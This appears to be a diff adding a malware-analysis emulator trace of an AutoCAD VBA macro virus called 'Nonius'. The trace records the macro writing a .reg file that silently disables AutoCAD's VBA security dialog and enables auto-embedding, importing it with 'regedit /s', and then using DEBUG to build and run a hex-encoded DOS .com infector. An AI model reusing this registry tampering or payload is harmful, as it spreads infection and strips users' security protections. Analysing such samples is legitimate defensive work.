@@ -1,0 +1,55 @@
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:3::AcadDocument_Activate , FullEvaluation    , AcadDocument_Activate()
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:13::virus , FullEvaluation    , virus()
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:14::virus , FullEvaluation    , Set VBEModel = Empty
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:15::virus , FullEvaluation    , On Error GoTo { target: "startgame" }
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:16::virus , FullEvaluation    , t1 = Object(Application.Preferences.Profiles.ActiveProfile)
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:17::virus , PartialEvaluation , Dir("c:\\navm.txt")
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:17::virus , PartialEvaluation , d1 = Dir("c:\\navm.txt")
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:19::virus , FullEvaluation    , Open "c:\\nec.reg" As 1
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:20::virus , HostAction        , Print 1 "REGEDIT4"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:21::virus , HostAction        , Print 1 "[HKEY_CURRENT_USER\\Software\\Autodesk\\AutoCAD\\R15.0\\ACAD-1:409\\Profiles\\\\acadvba]"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:22::virus , HostAction        , Print 1 ""; AutoEmbedding; "=dword:00000001"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:23::virus , HostAction        , Print 1 ""; AllowBreakOnErrors; "=dword:00000000"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:24::virus , HostAction        , Print 1 ""; ShowSecurityDlg; "=dword:00000000"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:25::virus , HostAction        , Print 1 "[HKEY_LOCAL_MACHINE\\Software\\Autodesk\\AutoCAD\\R15.0\\ACAD-1:409\\Profiles\\\\acadvba]"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:26::virus , HostAction        , Print 1 ""; AutoEmbedding; "=dword:00000001"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:27::virus , HostAction        , Print 1 ""; AllowBreakOnErrors; "=dword:00000000"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:28::virus , HostAction        , Print 1 ""; ShowSecurityDlg; "=dword:00000000"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:29::virus , FullEvaluation    , Close 1 
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:30::virus , FullEvaluation    , Reset
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:31::virus , HostAction        , Shell("regedit /s c:\\nec.reg")
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:32::virus , FullEvaluation    , Object(Application).Quit()
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:34::virus , FullEvaluation    , startgame:
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:35::virus , PartialEvaluation , FOR bounds unresolved
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:56::virus , EnvEmulation      , MsgBox("NAVM.Nonius", 0, "sample generated with navm...") -> 1
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:57::virus , FullEvaluation    , Open "c:\\com.nec" As 1
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:58::virus , HostAction        , Print 1 "e 0100  B9 32 00 B8 07 0E CD 10 BA 80 00 B4 1A CD 21 C3"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:59::virus , HostAction        , Print 1 "e 0110  B4 3D B0 02 BA 9E 00 CD 21 93 B4 40 B9 51 01 BA"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:60::virus , HostAction        , Print 1 "e 0120  00 01 CD 21 BA 80 00 B4 1A CD 21 C3 06 01 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:61::virus , HostAction        , Print 1 "e 0130  06 01 06 00 25 01 06 00 49 01 06 00 06 01 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:62::virus , HostAction        , Print 1 "e 0140  49 01 06 00 25 01 06 00 C4 00 06 00 06 01 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:63::virus , HostAction        , Print 1 "e 0150  06 01 06 00 25 01 06 00 49 01 06 00 06 01 0C 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:64::virus , HostAction        , Print 1 "e 0160  06 01 0C 00 06 01 06 00 06 01 06 00 25 01 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:65::virus , HostAction        , Print 1 "e 0170  49 01 06 00 5D 01 06 00 49 01 06 00 25 01 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:66::virus , HostAction        , Print 1 "e 0180  06 01 06 00 F6 00 06 00 C4 00 06 00 DC 00 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:67::virus , HostAction        , Print 1 "e 0190  F6 00 06 00 06 01 0C 00 06 01 0C 00 DC 00 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:68::virus , HostAction        , Print 1 "e 01A0  F6 00 06 00 DC 00 06 00 AE 00 06 00 DC 00 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:69::virus , HostAction        , Print 1 "e 01B0  F6 00 06 00 06 01 06 00 DC 00 06 00 C4 00 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:70::virus , HostAction        , Print 1 "e 01C0  DC 00 06 00 C4 00 06 00 AE 00 06 00 A4 00 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:71::virus , HostAction        , Print 1 "e 01D0  AE 00 06 00 C4 00 07 00 DC 00 06 00 F6 00 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:72::virus , HostAction        , Print 1 "e 01E0  DC 00 06 00 AE 00 06 00 DC 00 06 00 F6 00 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:73::virus , HostAction        , Print 1 "e 01F0  06 01 06 00 DC 00 07 00 C4 00 06 00 06 01 06 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:74::virus , HostAction        , Print 1 "e 0200  F6 00 06 00 25 01 06 00 06 01 0C 00 06 01 0C 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:75::virus , HostAction        , Print 1 "e 0210  00 00 2A 2E 63 6F 6D 00 2A 2A 2A 43 6F 6D 49 6E"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:76::virus , HostAction        , Print 1 "e 0220  66 65 63 74 6F 72 20 66 6F 72 20 27 4E 41 56 4D"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:77::virus , HostAction        , Print 1 "e 0230  27 20 62 79 20 4E 65 63 72 6F 6E 6F 6D 69 6B 6F"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:78::virus , HostAction        , Print 1 "e 0240  6E 2F 5A 65 72 6F 47 72 61 76 69 74 79 2A 2A 2A"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:79::virus , HostAction        , Print 1 "e 0250  00 00"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:80::virus , HostAction        , Print 1 "rcx"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:81::virus , HostAction        , Print 1 "151"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:82::virus , HostAction        , Print 1 "nC:\\COMD.COM"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:83::virus , HostAction        , Print 1 "w"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:84::virus , HostAction        , Print 1 "q"
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:85::virus , FullEvaluation    , Close 1 
+VBA:1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas:86::virus , HostAction        , Shell("c:\\comd.com")
+warning: entry point unknown; running callgraph-inferred entrypoint: 1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5/Nonius.bas::AcadDocument_Activate
